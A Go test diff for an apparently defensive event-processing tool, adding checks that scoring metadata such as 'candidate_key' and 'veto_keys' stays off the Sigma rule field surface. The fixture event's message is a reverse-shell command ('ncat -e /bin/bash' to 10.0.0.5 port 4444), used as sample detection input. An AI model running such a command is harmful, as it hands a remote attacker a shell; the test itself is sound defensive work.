@@ -39,9 +39,17 @@ func TestFieldsTaxonomy(t *testing.T) {
 		User:    "kroven",
 		Message: "ncat -e /bin/bash 10.0.0.5 4444",
 		Fields: map[string]string{
-			"dst_ip":         "10.0.0.5",
-			"parent_binary":  "/usr/bin/zsh",
-			"parent_cmdline": "-zsh",
+			"dst_ip":              "10.0.0.5",
+			"parent_binary":       "/usr/bin/zsh",
+			"parent_cmdline":      "-zsh",
+			"fp":                  "1:2:3@4",
+			"fp_verification":     "verified",
+			"score_qualifier":     "sock_raw",
+			"score_file_severity": "high",
+			"novelty":             "novel",
+			"base_severity":       "medium",
+			"candidate_key":       "secret-internal-key",
+			"veto_keys":           "one,two",
 		},
 	}
 	f := Fields(ev)
@@ -62,6 +70,11 @@ func TestFieldsTaxonomy(t *testing.T) {
 	}
 	if f["embra.type"] != event.TypeProcessExec {
 		t.Errorf("ham tip korunmadı: %+v", f)
+	}
+	for _, key := range []string{"embra.fp", "embra.fp_verification", "embra.score_qualifier", "embra.score_file_severity", "embra.novelty", "embra.base_severity", "embra.candidate_key", "embra.veto_keys"} {
+		if _, ok := f[key]; ok {
+			t.Errorf("scoring metadata Sigma yüzeyine sızdı: %s=%q", key, f[key])
+		}
 	}
 }
 
